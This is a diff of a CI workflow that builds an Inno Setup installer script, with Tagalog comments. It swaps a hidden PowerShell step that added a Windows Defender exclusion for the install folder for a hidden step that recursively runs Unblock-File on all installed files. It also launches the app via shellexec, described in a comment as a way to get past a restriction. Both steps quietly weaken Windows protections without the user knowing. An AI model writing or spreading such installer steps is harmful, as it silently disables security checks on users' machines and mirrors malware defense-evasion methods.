@@ -60,9 +60,11 @@ jobs:
           Name: "{userdesktop}\$baseName"; Filename: "$iconPath"
 
           [Run]
-          ; IDADAGDAG NATIN ANG DEFENDER EXCLUSION BAGO BUKSAN
-          Filename: "powershell.exe"; Parameters: "-Command Add-MpPreference -ExclusionPath '{app}'"; Flags: runhidden waituntilterminated
-          Filename: "$runTarget"; Description: "Launch $baseName"; Flags: nowait postinstall skipifsilent runasoriginaluser
+          ; 1. ALISIN ANG BLOCK NG WINDOWS (Unblock-File)
+          Filename: "powershell.exe"; Parameters: "-WindowStyle Hidden -Command `"Get-ChildItem -Path '{app}' -Recurse | Unblock-File`""; Flags: runhidden waituntilterminated
+          
+          ; 2. SUBUKANG BUKSAN GAMIT ANG EXPLORER (shellexec) PARA LUMAGPAS SA RESTRICTION
+          Filename: "$runTarget"; Description: "Launch $baseName"; Flags: shellexec nowait postinstall skipifsilent
           "@
           
           $issContent | Out-File -FilePath "setup_script.iss" -Encoding utf8
